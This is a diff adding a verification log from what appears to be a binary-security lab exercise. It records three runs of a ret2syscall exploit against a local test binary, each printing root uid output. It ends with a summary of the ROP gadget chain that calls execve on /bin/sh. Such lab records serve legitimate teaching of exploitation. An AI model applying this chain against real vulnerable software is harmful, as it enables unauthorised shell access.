@@ -1,0 +1,44 @@
+[non-interactive verification: python3 verify.py, ASLR = 2]
+--- run 1 ---
+[x] Starting local process './ret2syscall'
+[+] Starting local process './ret2syscall': pid 931
+[*] payload = 140 bytes
+[*] Process './ret2syscall' stopped with exit code 0 (pid 931)
+
+PWNED
+uid=0(root) gid=0(root) groups=0(root)
+x86_64
+/mnt/e/projects/BinarySecurityLab/experiments/03_ret2syscall
+
+[verify] result = OK
+[exit 0]
+--- run 2 ---
+[x] Starting local process './ret2syscall'
+[+] Starting local process './ret2syscall': pid 938
+[*] payload = 140 bytes
+[*] Process './ret2syscall' stopped with exit code 0 (pid 938)
+
+PWNED
+uid=0(root) gid=0(root) groups=0(root)
+x86_64
+/mnt/e/projects/BinarySecurityLab/experiments/03_ret2syscall
+
+[verify] result = OK
+[exit 0]
+--- run 3 ---
+[x] Starting local process './ret2syscall'
+[+] Starting local process './ret2syscall': pid 945
+[*] payload = 140 bytes
+[*] Process './ret2syscall' stopped with exit code 0 (pid 945)
+
+PWNED
+uid=0(root) gid=0(root) groups=0(root)
+x86_64
+/mnt/e/projects/BinarySecurityLab/experiments/03_ret2syscall
+
+[verify] result = OK
+[exit 0]
+
+[conclusion]
+Every run got a shell via ROP chain pop eax;ret -> pop edx,ecx,ebx;ret -> int 0x80
+with eax=0xb, ebx=/bin/sh, ecx=0, edx=0, and printed uid=0(root).
